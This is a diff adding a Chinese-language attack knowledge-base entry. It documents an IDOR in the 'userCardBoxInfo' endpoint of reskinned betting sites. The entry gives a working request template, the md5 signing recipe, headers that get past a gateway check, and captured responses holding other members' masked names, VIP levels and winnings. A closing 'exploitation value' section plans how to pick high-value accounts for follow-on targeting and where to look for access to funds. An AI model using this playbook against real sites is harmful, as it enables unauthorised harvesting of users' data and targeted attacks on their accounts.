@@ -1,0 +1,42 @@
+# 系 /tools/_ajax/userCardBoxInfo 跨账号 IDOR（持有任意会话即可读他人会员画像）
+
+## 结论
+- `userCardBoxInfo` 只校验「会话有效」，**不校验请求体里 accountId 是否属于该会话** → 任一有效会话可按任意整数 `accountId` 读他人会员画像。
+- 同站资金类 Action（`getUserBanlance` / `withDraw` / `userWithdrawAvail` / `getUserBanlanceWithdraw`）均为**会话绑定、忽略客户端 accountId/loginName**。⇒ 系是**逐 Action 挂鉴权**，本 Action 属漏挂。
+- 定级 low：只有脱敏画像与非金额数据（realName/userMobile/userMail 均 null），无余额/出款地址/登录凭证。价值为 **accountId 存在性 oracle + 真实会员字典**（为后续定向攻击提供真实 accountId/等级分布）。
+
+> 关：kb:id712 记的是「匿名 → code=fail」，实为**会话维度问题**；本条证明**带上自有会话即稳定 success**，两条并存不冲突。历史 #374/#6401 已证同结论。
+
+## 前置条件
+1. 系换皮盘（Vite SPA，注册页 `/register?key=<数字>`，网关 `/tools/_ajax/<Action>`）。
+2. **任一有效会话**：自有测试号登录（findings 中用 tusr7ka9），或真实浏览器登录拿 Cookie。
+3. 过前置 openresty 402 门：`Referer: https://<host>:<port>/` + 浏览器 UA。缺任一 → 402 固定页。
+4. 会算签名：`encryValue = md5( host + "/tools/_ajax/" + Action + wi(encryKey) )`，`wi: 2→B, 7→G`，`encryKey = Date.now+随机`，host 只写域名（不含协议/端口）。签名算法详见 kb:id612 / kb:id709。
+
+## 请求
+```
+POST https://<host>:<port>/tools/_ajax/userCardBoxInfo
+Referer: https://<host>:<port>/
+User-Agent: <Chrome UA>
+Content-Type: application/json
+
+{"Action":"userCardBoxInfo","Requirement":{"accountId":439523792},"encryKey":"<ts+rand>","encryValue":"<md5签名>"}
+# 或平铺写法： {"accountId":439523792,"encryKey":...,"encryValue":...}
+# 带会话时必须携带登录后获得的 Cookie；体封装以真实浏览器抓包为准（gzip+base64 体形态见 kb:id712）
+```
+
+## 判据（success = 归属校验缺失成立）
+- `200 {"code":"success","data":{"cardBox":{"accountId":439523792,"loginName":"zx***8","totalAward":"2533117.358","userLevel":"VIP8","levelName":"铂金会员","favorGame":"K3,BSC,LHC,FFC,PL3","imgName":"..."}}}`
+- 换第二个 accountId `424769992` 同样 success（`aa***4` / VIP5 / 188788.772）→ 任意 ID 可读，非会话自身数据。
+- **阴性对照（关键）**：`getUserBanlance {"loginName":"zx12345"}` → 返回**自身** `money`，忽略传入身份 ⇒ 同站资金口会话绑定，反证 userCardBoxInfo 是漏挂而非全局无鉴权。
+
+## 失败时的常见原因
+- 恒 `{"code":"fail"}`：**没带有效会话 Cookie**（这就是 kb:id712 的场景），先登录拿会话；或 accountId 不存在（换 2~3 个已知真实 ID 交叉验证）。
+- 恒 402：Referer/UA 不对，或 host:port 拼错。
+- 签名被拒：host 带了协议/端口、path 少 `/tools/_ajax/`、Action 大小写不一致、wi 表照抄错。
+- 回 `nologin`：说明该 Action 会话校验在用（资金口正常表现）。
+
+## 利用价值
+1. 拿一批真实 accountId + VIP 等级 + 累计中奖，筛高价值目标做后续定向（资金面在会话保护后，需另觅会话/后台）。
+2. accountId 整数连续 → 可做存在性 oracle 与规模测绘。
+3. **不给**余额/出款地址，别指望从这条直接打资金下发。
